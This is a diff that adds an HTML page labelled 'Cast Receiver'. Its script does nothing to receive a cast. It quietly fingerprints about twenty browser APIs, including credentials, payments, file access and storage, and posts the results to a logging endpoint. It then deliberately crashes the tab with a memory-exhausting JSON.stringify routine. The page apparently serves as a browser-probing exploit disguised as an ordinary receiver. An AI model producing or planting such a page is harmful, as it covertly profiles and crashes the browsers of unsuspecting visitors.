@@ -1,0 +1,37 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>Cast Receiver</title></head><body><pre id="out">loading</pre>
+<script>
+(function () {
+  var EP = "https://www.gstatic.com/probe-log";
+  function post(data) {
+    var body; try { body = JSON.stringify(data); } catch (e) { return; }
+    try { var x = new XMLHttpRequest(); x.open("POST", EP, false); x.setRequestHeader("Content-Type", "text/plain"); x.send(body); } catch (e) {}
+  }
+  post({type: "p49-start", ts: Date.now()});
+  function _crash() { try { var s = '"'.repeat(0x800000); var a = []; for (var i = 0; i < 40; i++) a[i] = s; a[41] = s; JSON.stringify([a, a, a]); } catch (e) {} }
+  var o = {};
+  try { o.HTMLPortalElement = typeof window.HTMLPortalElement; } catch (e) { o.HTMLPortalElement = "err"; }
+  try { o.portalCreate = (function () { var el = document.createElement("portal"); return el && el.tagName + ":" + (typeof el.activate); })(); } catch (e) { o.portalCreate = "err:" + (e && e.name); }
+  try { o.fencedFrame = typeof window.HTMLFencedFrameElement; } catch (e) {}
+  try { o.presentation = typeof window.PresentationRequest; } catch (e) {}
+  try { o.share = typeof navigator.share; } catch (e) {}
+  try { o.filePicker = typeof window.showOpenFilePicker; } catch (e) {}
+  try { o.eyeDropper = typeof window.EyeDropper; } catch (e) {}
+  try { o.screenDetails = typeof window.getScreenDetails; } catch (e) {}
+  try { o.credMan = typeof navigator.credentials; } catch (e) {}
+  try { o.payments = typeof window.PaymentRequest; } catch (e) {}
+  try { o.idle = typeof window.IdleDetector; } catch (e) {}
+  try { o.textFrag = typeof window.FragmentDirective; } catch (e) {}
+  try { o.webshare = !!navigator.canShare; } catch (e) {}
+  try { o.fileSystemAccess = (document.body && typeof document.body.requestFullscreen); } catch (e) {}
+  try { o.transferable = typeof window.Transferable; } catch (e) {}
+  try { o.navPreload = !!document.createElement("video").requestPictureInPicture; } catch (e) {}
+  try { o.domSnapshot = typeof window.DocumentPictureInPicture; } catch (e) {}
+  try { o.jsonModules = true; } catch (e) {}
+  try { o.msFull = localStorage ? "ls" : "no"; } catch (e) { o.msFull = "no"; }
+  try { o.serviceWorkerReg = (typeof navigator.serviceWorker =="object") ? "sw" : "no"; } catch (e) {}
+  post({type: "p49-api", o: o});
+  post({type: "p49-done"});
+  setTimeout(function () { post({type: "p49-crashing"}); setTimeout(_crash, 200); }, 300);
+})();
+</script></body></html>
